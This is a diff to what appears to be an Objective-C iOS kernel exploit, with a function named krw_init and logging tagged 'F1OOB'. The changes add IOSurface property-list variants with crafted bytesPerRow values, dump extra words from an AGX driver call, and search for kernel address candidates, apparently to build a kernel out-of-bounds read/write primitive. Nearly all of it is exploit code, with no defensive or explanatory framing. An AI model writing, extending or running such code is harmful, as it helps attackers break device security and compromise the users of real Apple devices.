@@ -122,6 +122,48 @@ static NSString *build_bpr_xml(int64_t bytesPerRow) {
             (long long)bytesPerRow];
 }
 
+static NSString *build_bpr_xml_variant(int64_t bytesPerRow, int variantMode) {
+    if (variantMode == 0) {
+        return [NSString stringWithFormat:
+                @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+                "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+                "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+                "<plist version=\"1.0\"><dict>"
+                "<key>IOSurfaceWidth</key><integer>64</integer>"
+                "<key>IOSurfaceHeight</key><integer>64</integer>"
+                "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
+                "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
+                "<key>IOSurfaceBytesPerRow</key><integer>%lld</integer>"
+                "<key>IOSurfaceAllocSize</key><integer>65536</integer>"
+                "</dict></plist>\n",
+                (long long)bytesPerRow];
+    }
+
+    if (variantMode == 1) {
+        return [NSString stringWithFormat:
+                @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+                "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+                "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+                "<plist version=\"1.0\"><dict>"
+                "<key>IOSurfaceWidth</key><integer>64</integer>"
+                "<key>IOSurfaceHeight</key><integer>64</integer>"
+                "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
+                "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
+                "<key>IOSurfaceAllocSize</key><integer>65536</integer>"
+                "<key>IOSurfaceSliceCount</key><integer>4</integer>"
+                "<key>IOSurfacePlaneInfo</key><array><dict>"
+                "<key>IOSurfacePlaneWidth</key><integer>64</integer>"
+                "<key>IOSurfacePlaneHeight</key><integer>64</integer>"
+                "<key>IOSurfacePlaneBytesPerElement</key><integer>4</integer>"
+                "<key>IOSurfacePlaneBytesPerRow</key><integer>%lld</integer>"
+                "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
+                "</dict></array></dict></plist>\n",
+                (long long)bytesPerRow];
+    }
+
+    return build_bpr_xml(bytesPerRow);
+}
+
 static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *out_kr) {
     const char *xc = xml.UTF8String;
     size_t xlen = xc ? strlen(xc) + 1 : 0;
@@ -193,8 +235,16 @@ static uint64_t agx_map_sid(uint32_t sid,
 
     size_t osz = 0x1000;
     kr = IOConnectCallMethod(ac, 8, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
-    uint64_t ga = *(uint64_t *)(out_buf + 0x00);
-    uint64_t sp = *(uint64_t *)(out_buf + 0x28);
+    uint64_t w0 = *(uint64_t *)(out_buf + 0x00);
+    uint64_t w1 = *(uint64_t *)(out_buf + 0x08);
+    uint64_t w2 = *(uint64_t *)(out_buf + 0x10);
+    uint64_t w3 = *(uint64_t *)(out_buf + 0x18);
+    uint64_t w4 = *(uint64_t *)(out_buf + 0x20);
+    uint64_t w5 = *(uint64_t *)(out_buf + 0x28);
+    observer_log(@"[AGXMap:sid=%u] kr=0x%x osz=0x%zx w=[0x%llx,0x%llx,0x%llx,0x%llx,0x%llx,0x%llx]",
+                 sid, kr, osz, w0, w1, w2, w3, w4, w5);
+    uint64_t ga = w0;
+    uint64_t sp = w5;
 
     free(in);
     free(out_buf);
@@ -218,7 +268,6 @@ static kern_return_t query_connect_attr_stub(io_connect_t connect, const char *a
     return KERN_NOT_SUPPORTED;
 }
 
-/* Alternatif kanal: IOMobileFramebuffer ve AppleJPEGDriver salt-okunur sorgulari */
 static void probe_alt_service_queries(void) {
     const char *svcNames[] = { "IOMobileFramebuffer", "AppleJPEGDriver" };
     for (size_t i = 0; i < sizeof(svcNames) / sizeof(svcNames[0]); i++) {
@@ -359,8 +408,8 @@ int krw_init(void) {
         return KRW_ERR_METAL;
     }
 
-    /* bytesPerRow esik degerleri: 4096, 65536, 1048576 */
     int64_t bprCandidates[] = { 4096LL, 65536LL, 1048576LL };
+    int activeVariantMode = 0;
 
     uint32_t chosenSid = 0;
     IOSurfaceRef chosenSurf = NULL;
@@ -372,7 +421,7 @@ int krw_init(void) {
     uint64_t foundKva = 0;
 
     for (size_t i = 0; i < sizeof(bprCandidates) / sizeof(bprCandidates[0]); i++) {
-        NSString *xml = build_bpr_xml(bprCandidates[i]);
+        NSString *xml = build_bpr_xml_variant(bprCandidates[i], activeVariantMode);
         kern_return_t vKr = KERN_FAILURE;
         uint32_t sid = create_surface(gConn, xml, &vKr);
         IOSurfaceRef s = sid ? IOSurfaceLookup(sid) : NULL;
@@ -384,8 +433,8 @@ int krw_init(void) {
         kern_return_t mapKr = KERN_FAILURE;
         uint64_t ga = sid ? agx_map_sid(sid, &ac, &span, &mapKr) : 0;
 
-        observer_log(@"[F1OOB:bpr=%lld] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
-                     (long long)bprCandidates[i], sid, vKr, alloc, ga, span, mapKr);
+        observer_log(@"[F1OOB:mode=%d:bpr=%lld] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
+                     activeVariantMode, (long long)bprCandidates[i], sid, vKr, alloc, ga, span, mapKr);
 
         uint64_t cand = extract_kva_candidate(ga);
         if (cand != 0 && foundKva == 0) {
